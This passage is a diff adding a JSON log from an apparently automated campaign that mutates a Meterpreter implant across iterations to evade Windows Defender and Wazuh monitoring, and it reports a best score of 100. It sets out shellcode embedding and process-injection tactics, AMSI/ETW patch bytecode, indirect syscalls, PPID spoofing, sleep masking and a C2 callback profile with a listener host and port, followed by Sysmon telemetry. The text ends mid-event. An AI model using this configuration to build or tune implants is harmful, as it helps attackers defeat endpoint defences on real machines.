@@ -1,0 +1,5771 @@
+{
+  "campaign": {
+    "mode": "live",
+    "current_iteration": 5,
+    "max_iterations": 10,
+    "target_score": 80.0,
+    "best_score": 100.0,
+    "is_running": false,
+    "started_at": 1796394345824.7822,
+    "session_id": "session_20261204_212544_live_xdr_active_all_ucb_only",
+    "min_iterations": 1,
+    "defender_mode": "active",
+    "monitoring_scope": "all",
+    "algorithm": "ucb_only",
+    "snapshot_name": "Clean_Baseline"
+  },
+  "steps": [
+    {
+      "step_index": 0,
+      "name": "Pre-flight",
+      "status": "SUCCESS",
+      "duration_ms": 132083,
+      "error": null
+    },
+    {
+      "step_index": 1,
+      "name": "Goal",
+      "status": "SUCCESS",
+      "duration_ms": 10,
+      "error": null
+    },
+    {
+      "step_index": 2,
+      "name": "Planning",
+      "status": "SUCCESS",
+      "duration_ms": 21411,
+      "error": null
+    },
+    {
+      "step_index": 3,
+      "name": "Build",
+      "status": "SUCCESS",
+      "duration_ms": 59716,
+      "error": null
+    },
+    {
+      "step_index": 4,
+      "name": "Deploy",
+      "status": "SUCCESS",
+      "duration_ms": 32612,
+      "error": null
+    },
+    {
+      "step_index": 5,
+      "name": "Execute",
+      "status": "SUCCESS",
+      "duration_ms": 52414,
+      "error": null
+    },
+    {
+      "step_index": 6,
+      "name": "Telemetry",
+      "status": "SUCCESS",
+      "duration_ms": 31724,
+      "error": null
+    },
+    {
+      "step_index": 7,
+      "name": "Evaluate",
+      "status": "SUCCESS",
+      "duration_ms": 683,
+      "error": null
+    }
+  ],
+  "current_scorecard": {
+    "static_evasion_score": 100.0,
+    "behavioral_stealth_score": 100.0,
+    "callback_stability_score": 100.0,
+    "total_weighted_score": 100.0,
+    "deduction_details": []
+  },
+  "score_history": [
+    {
+      "iteration": 1,
+      "scorecard": {
+        "static_evasion_score": 0.0,
+        "behavioral_stealth_score": 0.0,
+        "callback_stability_score": 0.0,
+        "total_weighted_score": 0.0,
+        "deduction_details": [
+          {
+            "source": "defender_static",
+            "points_lost": 25.0,
+            "detail": "Defender static detection: 2 event(s) (EID 1116/1117) -> S_static=0"
+          },
+          {
+            "source": "behavioral_telemetry",
+            "points_lost": 50.0,
+            "detail": "Defender behavioral monitoring alert -> S_behavior=0"
+          },
+          {
+            "source": "c2_callback",
+            "points_lost": 25.0,
+            "detail": "C2 callback stability=0 (status=Static_Blocked, latency=0.0ms)"
+          }
+        ]
+      },
+      "selected_tactic": "SLOT_1_00_raw",
+      "mutated_slot": "slot_1",
+      "slot_configuration": {
+        "slot_1": {
+          "slot_id": "slot_1",
+          "slot_label": "Static Signature Evasion",
+          "tactic_id": "SLOT_1_00_raw",
+          "name": "Raw Unencrypted Shellcode (Dirty IAT Baseline)",
+          "tier": 1,
+          "description": "Embed raw meterpreter shellcode unencrypted in a custom executable PE section (.sc, IMAGE_SCN_MEM_EXECUTE) with no obfuscation and direct static Win32 API imports (VirtualAllocEx, WriteProcessMemory, CreateRemoteThread linked in IAT). Serves as intentional dirty baseline guaranteed to trigger Defender Event 1116 static heuristic signature scan immediately on file drop \u2014 executable section + high entropy + dirty IAT is the canonical static-detection profile.",
+          "target_bottleneck": "static_signature",
+          "status": "MUTATED"
+        },
+        "slot_2": {
+          "slot_id": "slot_2",
+          "slot_label": "AMSI / ETW Memory Patching",
+          "tactic_id": "SLOT_2_00_vanilla",
+          "name": "No AMSI/ETW Bypass",
+          "tier": 1,
+          "description": "Skip all AMSI/ETW patching. Meterpreter shellcode executes unprotected in memory, triggering Defender AMSI scan via Event 1117 as shellcode buffer appears in RAM.",
+          "target_bottleneck": "amsi_detection",
+          "status": "ACTIVE"
+        },
+        "slot_3": {
+          "slot_id": "slot_3",
+          "slot_label": "Syscall & Hook Bypass",
+          "tactic_id": "SLOT_3_00_winapi",
+          "name": "Standard Win32 API (No Syscall Bypass)",
+          "tier": 1,
+          "description": "Use standard VirtualAlloc RWX + CreateThread via hooked Win32 exports. Defender hooks NtCreateThreadEx/NtAllocateVirtualMemory via NTDLL, triggering behavioral detection (Sysmon Event 10 / Defender Event 1116).",
+          "target_bottleneck": "syscall_detection",
+          "status": "ACTIVE"
+        },
+        "slot_4": {
+          "slot_id": "slot_4",
+          "slot_label": "Process Injection Technique",
+          "tactic_id": "SLOT_4_00_remotethread",
+          "name": "Classic CreateRemoteThread",
+          "tier": 1,
+          "description": "Standard CreateRemoteThread injection into RuntimeBroker.exe. Generates Sysmon Event 8 (CreateRemoteThread) which Wazuh flags as suspicious cross-process injection activity, scoring penalty 25-30pts.",
+          "target_bottleneck": "injection_detection",
+          "status": "ACTIVE"
+        }
+      },
+      "classification_status": "Static_Blocked",
+      "furthest_stage": "BUILD_SUCCESS",
+      "stage_outcomes": {
+        "STAGE_1": "NOT_REACHED",
+        "STAGE_2": "NOT_REACHED",
+        "STAGE_3": "NOT_REACHED",
+        "STAGE_4": "NOT_REACHED"
+      },
+      "locked_slots": [],
+      "bottleneck_slot": "slot_1",
+      "deduction_details": [
+        {
+          "source": "defender_static",
+          "points_lost": 25.0,
+          "detail": "Defender static detection: 2 event(s) (EID 1116/1117) -> S_static=0"
+        },
+        {
+          "source": "behavioral_telemetry",
+          "points_lost": 50.0,
+          "detail": "Defender behavioral monitoring alert -> S_behavior=0"
+        },
+        {
+          "source": "c2_callback",
+          "points_lost": 25.0,
+          "detail": "C2 callback stability=0 (status=Static_Blocked, latency=0.0ms)"
+        }
+      ],
+      "state_update": {
+        "action": "PROMOTED_NEW_BEST",
+        "delta_score": 0.0,
+        "active_config": {
+          "static_profile": {
+            "encryption_algo": "none",
+            "api_hashing_algo": "none",
+            "api_hash_seed": 42,
+            "padding_size_kb": 0,
+            "target_section": ".text",
+            "packing_method": "none",
+            "anti_debug": "disabled",
+            "string_encoding": "xor_encoded",
+            "resource_stomping": false
+          },
+          "dynamic_profile": {
+            "syscall_method": "indirect",
+            "ssn_resolution": "hells_gate",
+            "syscall_stub": "jumper",
+            "call_stack_spoof": "enabled",
+            "injection_method": "remote_thread",
+            "target_process": "RuntimeBroker.exe",
+            "benign_dll": "mscoree.dll",
+            "shellcode_source": "embedded",
+            "payload_format": null,
+            "ppid_spoof": true,
+            "spoof_parent": "explorer.exe",
+            "sleep_mask": true,
+            "sleep_mask_method": "ekko"
+          },
+          "supporting_profile": {
+            "etw_mode": "patch_etweventwrite",
+            "target_provider": "{F4E1897C-BB5D-5668-F1D8-040F4D8DD344}",
+            "patch_location": "head_patch",
+            "patch_bytecode": "33C0C3",
+            "session_control": false,
+            "multiple_providers": [],
+            "amsi_mode": "patch_amsiscanbuffer",
+            "patch_method": "hwbp",
+            "return_code": "0x80070057",
+            "target_dll": "amsi.dll",
+            "bypass_persistence": false,
+            "c2_profile": "https",
+            "sleep_time": 60,
+            "jitter_percent": 30,
+            "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+            "uri_patterns": [
+              "/api/v2/jobs",
+              "/cm/[a-z0-9]+",
+              "/push"
+            ],
+            "custom_headers": {
+              "Accept": "application/json",
+              "Connection": "keep-alive"
+            },
+            "domain_fronting": false,
+            "cdn_provider": "cloudflare",
+            "redirector_infrastructure": true,
+            "redirector_type": "filtering",
+            "decoy_site": "https://www.microsoft.com",
+            "encoding_method": "base64",
+            "proxy_chain": []
+          },
+          "slot_1_tactic": "SLOT_1_00_raw",
+          "slot_2_tactic": "SLOT_2_00_vanilla",
+          "slot_3_tactic": "SLOT_3_00_winapi",
+          "slot_4_tactic": "SLOT_4_00_remotethread"
+        },
+        "active_digest": {
+          "locked_success": {},
+          "bottleneck": "static_signature",
+          "bottleneck_details": {},
+          "available_tactics": [
+            "SLOT_1_01",
+            "SLOT_1_02",
+            "SLOT_1_03",
+            "SLOT_1_04",
+            "SLOT_1_00_raw"
+          ],
+          "tried_tactics": [],
+          "furthest_stage": "BUILD_SUCCESS",
+          "locked_slots": [],
+          "bottleneck_slot": "slot_1",
+          "failure_mode": "EXECUTION_BLOCKED_OR_TERMINATED",
+          "telemetry_digest": [
+            {
+              "rule_id": "defender_1116",
+              "level": 10,
+              "description": "Windows Defender: Antimalware platform detected  potentially unwanted software ()",
+              "mitre_techniques": [],
+              "sysmon_event_id": "1116",
+              "count": 1
+            },
+            {
+              "rule_id": "defender_1117",
+              "level": 10,
+              "description": "Windows Defender: Antimalware platform performed an action to protect you from potentially unwanted software ()",
+              "mitre_techniques": [],
+              "sysmon_event_id": "1117",
+              "count": 1
+            }
+          ],
+          "current_tier": 1,
+          "stage_outcomes": {
+            "STAGE_1": "NOT_REACHED",
+            "STAGE_2": "NOT_REACHED",
+            "STAGE_3": "NOT_REACHED",
+            "STAGE_4": "NOT_REACHED"
+          }
+        },
+        "current_tier": 1
+      },
+      "timestamp": "2026-12-04T21:32:56.498204",
+      "time_to_detect_seconds": 41.4,
+      "steps": [
+        {
+          "step_index": 0,
+          "name": "Pre-flight",
+          "status": "SUCCESS",
+          "duration_ms": 157009,
+          "error": null
+        },
+        {
+          "step_index": 1,
+          "name": "Goal",
+          "status": "SUCCESS",
+          "duration_ms": 10,
+          "error": null
+        },
+        {
+          "step_index": 2,
+          "name": "Planning",
+          "status": "SUCCESS",
+          "duration_ms": 0,
+          "error": null
+        },
+        {
+          "step_index": 3,
+          "name": "Build",
+          "status": "SUCCESS",
+          "duration_ms": 91871,
+          "error": null
+        },
+        {
+          "step_index": 4,
+          "name": "Deploy",
+          "status": "SUCCESS",
+          "duration_ms": 54041,
+          "error": null
+        },
+        {
+          "step_index": 5,
+          "name": "Execute",
+          "status": "SUCCESS",
+          "duration_ms": 91872,
+          "error": null
+        },
+        {
+          "step_index": 6,
+          "name": "Telemetry",
+          "status": "SUCCESS",
+          "duration_ms": 34964,
+          "error": null
+        },
+        {
+          "step_index": 7,
+          "name": "Evaluate",
+          "status": "SUCCESS",
+          "duration_ms": 818,
+          "error": null
+        }
+      ],
+      "events": [
+        {
+          "event_id": "1116",
+          "timestamp": 1796394690.325,
+          "event_type": "defender_static",
+          "rule_name": "Windows Defender: Antimalware platform detected  potentially unwanted software ()",
+          "source": "Wazuh",
+          "details": {
+            "rule_id": "62123",
+            "rule_level": 12,
+            "process_name": "unknown",
+            "image": "",
+            "target_image": "",
+            "command_line": "",
+            "granted_access": "",
+            "mitre_ids": [],
+            "mitre_tactics": [],
+            "count": 3,
+            "detection_scope": "static",
+            "detection_type": "static"
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "1117",
+          "timestamp": 1796394697.425,
+          "event_type": "defender_static",
+          "rule_name": "Windows Defender: Antimalware platform performed an action to protect you from potentially unwanted software ()",
+          "source": "Wazuh",
+          "details": {
+            "rule_id": "62124",
+            "rule_level": 3,
+            "process_name": "unknown",
+            "image": "",
+            "target_image": "",
+            "command_line": "",
+            "granted_access": "",
+            "mitre_ids": [],
+            "mitre_tactics": [],
+            "count": 2,
+            "detection_scope": "static",
+            "detection_type": "static"
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "5007",
+          "timestamp": 1796394690.248,
+          "event_type": "behavioral",
+          "rule_name": "Windows Defender: Antimalware platform feature configuration changed",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "62154",
+            "rule_level": 5,
+            "process_name": "unknown",
+            "image": "",
+            "target_image": "",
+            "command_line": "",
+            "granted_access": "",
+            "mitre_ids": [],
+            "mitre_tactics": [],
+            "count": 13
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "4624",
+          "timestamp": 1796394692.035,
+          "event_type": "behavioral",
+          "rule_name": "Windows Logon Success",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "60106",
+            "rule_level": 3,
+            "process_name": "unknown",
+            "image": "",
+            "target_image": "",
+            "command_line": "",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1078"
+            ],
+            "mitre_tactics": [
+              "Defense Evasion",
+              "Persistence",
+              "Privilege Escalation",
+              "Initial Access"
+            ],
+            "count": 3
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "4672",
+          "timestamp": 1796394692.06,
+          "event_type": "behavioral",
+          "rule_name": "Special privileges assigned to new logon.",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "67028",
+            "rule_level": 3,
+            "process_name": "unknown",
+            "image": "",
+            "target_image": "",
+            "command_line": "",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1484"
+            ],
+            "mitre_tactics": [
+              "Defense Evasion",
+              "Privilege Escalation"
+            ],
+            "count": 5
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "1",
+          "timestamp": 1796394694.31,
+          "event_type": "behavioral",
+          "rule_name": "Windows command prompt started by an abnormal process",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92052",
+            "rule_level": 4,
+            "process_name": "cmd.exe",
+            "image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+            "target_image": "",
+            "command_line": "\\\"c:\\\\windows\\\\system32\\\\cmd.exe\\\" /c \\\"powershell -Command \\\"Start-Sleep -Seconds 10\\\"\\\"",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1059.003"
+            ],
+            "mitre_tactics": [
+              "Execution"
+            ],
+            "count": 1
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "1",
+          "timestamp": 1796394694.929,
+          "event_type": "behavioral",
+          "rule_name": "Suspicious Windows cmd shell execution",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92032",
+            "rule_level": 3,
+            "process_name": "powershell.exe",
+            "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+            "target_image": "",
+            "command_line": "powershell  -Command \\\"Start-Sleep -Seconds 10\\\"",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1087",
+              "T1059.003"
+            ],
+            "mitre_tactics": [
+              "Discovery",
+              "Execution"
+            ],
+            "count": 1
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "1",
+          "timestamp": 1796394695.078,
+          "event_type": "behavioral",
+          "rule_name": "Discovery activity executed",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92031",
+            "rule_level": 3,
+            "process_name": "net.exe",
+            "image": "C:\\\\Windows\\\\SysWOW64\\\\net.exe",
+            "target_image": "",
+            "command_line": "net.exe accounts",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1087"
+            ],
+            "mitre_tactics": [
+              "Discovery"
+            ],
+            "count": 5
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "11",
+          "timestamp": 1796394695.332,
+          "event_type": "behavioral",
+          "rule_name": "Executable file dropped in folder commonly used by malware",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92213",
+            "rule_level": 15,
+            "process_name": "powershell.exe",
+            "image": "C:\\\\WINDOWS\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+            "target_image": "",
+            "command_line": "",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1105"
+            ],
+            "mitre_tactics": [
+              "Command and Control"
+            ],
+            "count": 2
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "4104",
+          "timestamp": 1796394695.634,
+          "event_type": "behavioral",
+          "rule_name": "Powershell executing process discovery",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "91815",
+            "rule_level": 4,
+            "process_name": "unknown",
+            "image": "",
+            "target_image": "",
+            "command_line": " $ErrorActionPreference = \\\"Continue\\\" Set-Location \\\"C:\\\\AgentWorkspace\\\\bin\\\" Get-Process -Name \\\"payload_iter_1\\\" -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue  # Background job: poll TCP connections $pollJob = ...[TRUNCATED]",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1057"
+            ],
+            "mitre_tactics": [
+              "Discovery"
+            ],
+            "count": 1
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "1",
+          "timestamp": 1796394696.364,
+          "event_type": "behavioral",
+          "rule_name": "Windows command prompt started by an abnormal process",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92052",
+            "rule_level": 4,
+            "process_name": "cmd.exe",
+            "image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+            "target_image": "",
+            "command_line": "\\\"c:\\\\windows\\\\system32\\\\cmd.exe\\\" /c \\\"sftp-server.exe \\\"",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1059.003"
+            ],
+            "mitre_tactics": [
+              "Execution"
+            ],
+            "count": 1
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "1",
+          "timestamp": 1796394696.488,
+          "event_type": "behavioral",
+          "rule_name": "Suspicious Windows cmd shell execution",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92032",
+            "rule_level": 3,
+            "process_name": "sftp-server.exe",
+            "image": "C:\\\\Windows\\\\System32\\\\OpenSSH\\\\sftp-server.exe",
+            "target_image": "",
+            "command_line": "\\\"sftp-server.exe \\\"",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1087",
+              "T1059.003"
+            ],
+            "mitre_tactics": [
+              "Discovery",
+              "Execution"
+            ],
+            "count": 1
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "1",
+          "timestamp": 1796394696.573,
+          "event_type": "behavioral",
+          "rule_name": "Windows command prompt started by an abnormal process",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92052",
+            "rule_level": 4,
+            "process_name": "cmd.exe",
+            "image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+            "target_image": "",
+            "command_line": "\\\"c:\\\\windows\\\\system32\\\\cmd.exe\\\" /c \\\"powershell -ExecutionPolicy Bypass -File \\\"C:\\\\AgentWorkspace\\\\exec_probe.ps1\\\"\\\"",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1059.003"
+            ],
+            "mitre_tactics": [
+              "Execution"
+            ],
+            "count": 1
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "1",
+          "timestamp": 1796394697.059,
+          "event_type": "behavioral",
+          "rule_name": "Powershell process spawned powershell instance",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92027",
+            "rule_level": 4,
+            "process_name": "powershell.exe",
+            "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+            "target_image": "",
+            "command_line": "\\\"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\\\" -Version 5.1 -s -NoLogo -NoProfile",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1059.001"
+            ],
+            "mitre_tactics": [
+              "Execution"
+            ],
+            "count": 1
+          },
+          "iteration": 1
+        },
+        {
+          "event_id": "11",
+          "timestamp": 1796394697.158,
+          "event_type": "behavioral",
+          "rule_name": "Executable file dropped in folder commonly used by malware",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92213",
+            "rule_level": 15,
+            "process_name": "powershell.exe",
+            "image": "C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe",
+            "target_image": "",
+            "command_line": "",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1105"
+            ],
+            "mitre_tactics": [
+              "Command and Control"
+            ],
+            "count": 2
+          },
+          "iteration": 1
+        }
+      ]
+    },
+    {
+      "iteration": 2,
+      "scorecard": {
+        "static_evasion_score": 100.0,
+        "behavioral_stealth_score": 0.0,
+        "callback_stability_score": 0.0,
+        "total_weighted_score": 25.0,
+        "deduction_details": [
+          {
+            "source": "behavioral_telemetry",
+            "points_lost": 50.0,
+            "detail": "Defender behavioral monitoring alert -> S_behavior=0"
+          },
+          {
+            "source": "c2_callback",
+            "points_lost": 25.0,
+            "detail": "C2 callback stability=0 (status=Runtime_Error, latency=0.0ms)"
+          }
+        ]
+      },
+      "selected_tactic": "SLOT_1_01",
+      "mutated_slot": "slot_1",
+      "slot_configuration": {
+        "slot_1": {
+          "slot_id": "slot_1",
+          "slot_label": "Static Signature Evasion",
+          "tactic_id": "SLOT_1_01",
+          "name": "Resource Obfuscation Only (No Dynamic Resolver)",
+          "tier": 1,
+          "description": "Naive static baseline: stores raw shellcode in PE resource section (RCDATA) and calls FindResourceA/LoadResource/LockResource/SizeofResource directly on the IAT \u2014 no Dynamic API Resolver, no XOR string hiding. The shellcode in .rsrc remains unpadded and retains high Shannon entropy (H > 6.8), leaving it highly vulnerable to Defender ML static heuristic signature scans (Event 1116).",
+          "target_bottleneck": "static_signature",
+          "status": "MUTATED"
+        },
+        "slot_2": {
+          "slot_id": "slot_2",
+          "slot_label": "AMSI / ETW Memory Patching",
+          "tactic_id": "SLOT_2_00_vanilla",
+          "name": "No AMSI/ETW Bypass",
+          "tier": 1,
+          "description": "Skip all AMSI/ETW patching. Meterpreter shellcode executes unprotected in memory, triggering Defender AMSI scan via Event 1117 as shellcode buffer appears in RAM.",
+          "target_bottleneck": "amsi_detection",
+          "status": "ACTIVE"
+        },
+        "slot_3": {
+          "slot_id": "slot_3",
+          "slot_label": "Syscall & Hook Bypass",
+          "tactic_id": "SLOT_3_00_winapi",
+          "name": "Standard Win32 API (No Syscall Bypass)",
+          "tier": 1,
+          "description": "Use standard VirtualAlloc RWX + CreateThread via hooked Win32 exports. Defender hooks NtCreateThreadEx/NtAllocateVirtualMemory via NTDLL, triggering behavioral detection (Sysmon Event 10 / Defender Event 1116).",
+          "target_bottleneck": "syscall_detection",
+          "status": "ACTIVE"
+        },
+        "slot_4": {
+          "slot_id": "slot_4",
+          "slot_label": "Process Injection Technique",
+          "tactic_id": "SLOT_4_00_remotethread",
+          "name": "Classic CreateRemoteThread",
+          "tier": 1,
+          "description": "Standard CreateRemoteThread injection into RuntimeBroker.exe. Generates Sysmon Event 8 (CreateRemoteThread) which Wazuh flags as suspicious cross-process injection activity, scoring penalty 25-30pts.",
+          "target_bottleneck": "injection_detection",
+          "status": "ACTIVE"
+        }
+      },
+      "classification_status": "Runtime_Error",
+      "furthest_stage": "BUILD_SUCCESS",
+      "stage_outcomes": {
+        "STAGE_1": "NOT_REACHED",
+        "STAGE_2": "NOT_REACHED",
+        "STAGE_3": "NOT_REACHED",
+        "STAGE_4": "NOT_REACHED"
+      },
+      "locked_slots": [],
+      "bottleneck_slot": "slot_1",
+      "deduction_details": [
+        {
+          "source": "behavioral_telemetry",
+          "points_lost": 50.0,
+          "detail": "Defender behavioral monitoring alert -> S_behavior=0"
+        },
+        {
+          "source": "c2_callback",
+          "points_lost": 25.0,
+          "detail": "C2 callback stability=0 (status=Runtime_Error, latency=0.0ms)"
+        }
+      ],
+      "state_update": {
+        "action": "PROMOTED_NEW_BEST",
+        "delta_score": 25.0,
+        "active_config": {
+          "static_profile": {
+            "encryption_algo": "none",
+            "api_hashing_algo": "none",
+            "api_hash_seed": 42,
+            "padding_size_kb": 0,
+            "target_section": ".text",
+            "packing_method": "none",
+            "anti_debug": "disabled",
+            "string_encoding": "xor_encoded",
+            "resource_stomping": false
+          },
+          "dynamic_profile": {
+            "syscall_method": "indirect",
+            "ssn_resolution": "hells_gate",
+            "syscall_stub": "jumper",
+            "call_stack_spoof": "enabled",
+            "injection_method": "remote_thread",
+            "target_process": "RuntimeBroker.exe",
+            "benign_dll": "mscoree.dll",
+            "shellcode_source": "resource",
+            "payload_format": null,
+            "ppid_spoof": true,
+            "spoof_parent": "explorer.exe",
+            "sleep_mask": true,
+            "sleep_mask_method": "ekko",
+            "target_exe": null,
+            "target_dll": null
+          },
+          "supporting_profile": {
+            "etw_mode": "patch_etweventwrite",
+            "target_provider": "{F4E1897C-BB5D-5668-F1D8-040F4D8DD344}",
+            "patch_location": "head_patch",
+            "patch_bytecode": "33C0C3",
+            "session_control": false,
+            "multiple_providers": [],
+            "amsi_mode": "patch_amsiscanbuffer",
+            "patch_method": "hwbp",
+            "return_code": "0x80070057",
+            "target_dll": "amsi.dll",
+            "bypass_persistence": false,
+            "c2_profile": "https",
+            "sleep_time": 60,
+            "jitter_percent": 30,
+            "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+            "uri_patterns": [
+              "/api/v2/jobs",
+              "/cm/[a-z0-9]+",
+              "/push"
+            ],
+            "custom_headers": {
+              "Accept": "application/json",
+              "Connection": "keep-alive"
+            },
+            "domain_fronting": false,
+            "cdn_provider": "cloudflare",
+            "redirector_infrastructure": true,
+            "redirector_type": "filtering",
+            "decoy_site": "https://www.microsoft.com",
+            "encoding_method": "base64",
+            "proxy_chain": [],
+            "etw_target_dll": "ntdll.dll",
+            "etw_provider": "{F4E1897C-BB5D-5668-F1D8-040F4D8DD344}",
+            "etw_patch_location": "head_patch",
+            "etw_patch_bytecode": "33C0C3",
+            "amsi_return_code": "0x80070057",
+            "amsi_patch_method": "inline_patch"
+          },
+          "slot_1_tactic": "SLOT_1_01",
+          "slot_2_tactic": "SLOT_2_00_vanilla",
+          "slot_3_tactic": "SLOT_3_00_winapi",
+          "slot_4_tactic": "SLOT_4_00_remotethread",
+          "shellcode_source": "resource",
+          "resource_type": "RCDATA",
+          "resource_id": 103,
+          "kali_host": "192.168.152.10",
+          "kali_port": 4444,
+          "shellcode_hex": null,
+          "shellcode_xor_key": null,
+          "sleep_duration": 5
+        },
+        "active_digest": {
+          "locked_success": {},
+          "bottleneck": "static_signature",
+          "bottleneck_details": {},
+          "available_tactics": [
+            "SLOT_1_01",
+            "SLOT_1_02",
+            "SLOT_1_03",
+            "SLOT_1_04",
+            "SLOT_1_00_raw"
+          ],
+          "tried_tactics": [],
+          "furthest_stage": "BUILD_SUCCESS",
+          "locked_slots": [],
+          "bottleneck_slot": "slot_1",
+          "failure_mode": "EXECUTION_BLOCKED_OR_TERMINATED",
+          "telemetry_digest": [
+            {
+              "rule_id": "sysmon_11",
+              "level": 15,
+              "description": "Executable file dropped in folder commonly used by malware",
+              "mitre_techniques": [],
+              "sysmon_event_id": "11",
+              "count": 2
+            },
+            {
+              "rule_id": "sysmon_1000",
+              "level": 9,
+              "description": "Windows application error event.",
+              "mitre_techniques": [],
+              "sysmon_event_id": "1000",
+              "count": 1
+            }
+          ],
+          "current_tier": 1,
+          "stage_outcomes": {
+            "STAGE_1": "NOT_REACHED",
+            "STAGE_2": "NOT_REACHED",
+            "STAGE_3": "NOT_REACHED",
+            "STAGE_4": "NOT_REACHED"
+          }
+        },
+        "current_tier": 1
+      },
+      "timestamp": "2026-12-04T21:40:53.131013",
+      "time_to_detect_seconds": 46.8,
+      "steps": [
+        {
+          "step_index": 0,
+          "name": "Pre-flight",
+          "status": "SUCCESS",
+          "duration_ms": 176945,
+          "error": null
+        },
+        {
+          "step_index": 1,
+          "name": "Goal",
+          "status": "SUCCESS",
+          "duration_ms": 10,
+          "error": null
+        },
+        {
+          "step_index": 2,
+          "name": "Planning",
+          "status": "SUCCESS",
+          "duration_ms": 24227,
+          "error": null
+        },
+        {
+          "step_index": 3,
+          "name": "Build",
+          "status": "SUCCESS",
+          "duration_ms": 101922,
+          "error": null
+        },
+        {
+          "step_index": 4,
+          "name": "Deploy",
+          "status": "SUCCESS",
+          "duration_ms": 84606,
+          "error": null
+        },
+        {
+          "step_index": 5,
+          "name": "Execute",
+          "status": "SUCCESS",
+          "duration_ms": 56404,
+          "error": null
+        },
+        {
+          "step_index": 6,
+          "name": "Telemetry",
+          "status": "SUCCESS",
+          "duration_ms": 31855,
+          "error": null
+        },
+        {
+          "step_index": 7,
+          "name": "Evaluate",
+          "status": "SUCCESS",
+          "duration_ms": 635,
+          "error": null
+        }
+      ],
+      "events": [
+        {
+          "event_id": "1",
+          "timestamp": 1796395211.01,
+          "event_type": "behavioral",
+          "rule_name": "Discovery activity executed",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92031",
+            "rule_level": 3,
+            "process_name": "net.exe",
+            "image": "C:\\\\Windows\\\\SysWOW64\\\\net.exe",
+            "target_image": "",
+            "command_line": "net.exe accounts",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1087"
+            ],
+            "mitre_tactics": [
+              "Discovery"
+            ],
+            "count": 3
+          },
+          "iteration": 2
+        },
+        {
+          "event_id": "4672",
+          "timestamp": 1796395211.072,
+          "event_type": "behavioral",
+          "rule_name": "Special privileges assigned to new logon.",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "67028",
+            "rule_level": 3,
+            "process_name": "unknown",
+            "image": "",
+            "target_image": "",
+            "command_line": "",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1484"
+            ],
+            "mitre_tactics": [
+              "Defense Evasion",
+              "Privilege Escalation"
+            ],
+            "count": 6
+          },
+          "iteration": 2
+        },
+        {
+          "event_id": "4624",
+          "timestamp": 1796395211.271,
+          "event_type": "behavioral",
+          "rule_name": "Windows Logon Success",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "60106",
+            "rule_level": 3,
+            "process_name": "unknown",
+            "image": "",
+            "target_image": "",
+            "command_line": "",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1078"
+            ],
+            "mitre_tactics": [
+              "Defense Evasion",
+              "Persistence",
+              "Privilege Escalation",
+              "Initial Access"
+            ],
+            "count": 4
+          },
+          "iteration": 2
+        },
+        {
+          "event_id": "1",
+          "timestamp": 1796395211.282,
+          "event_type": "behavioral",
+          "rule_name": "Windows command prompt started by an abnormal process",
+          "source": "Sysmon",
+          "details": {
+            "rule_id": "92052",
+            "rule_level": 4,
+            "process_name": "cmd.exe",
+            "image": "C:\\\\Windows\\\\System32\\\\cmd.exe",
+            "target_image": "",
+            "command_line": "\\\"c:\\\\windows\\\\system32\\\\cmd.exe\\\" /c \\\"powershell -Command \\\"Start-Sleep -Seconds 10\\\"\\\"",
+            "granted_access": "",
+            "mitre_ids": [
+              "T1059.003"
+            ],
+            "mitre_tactics": [
+              "Execution"
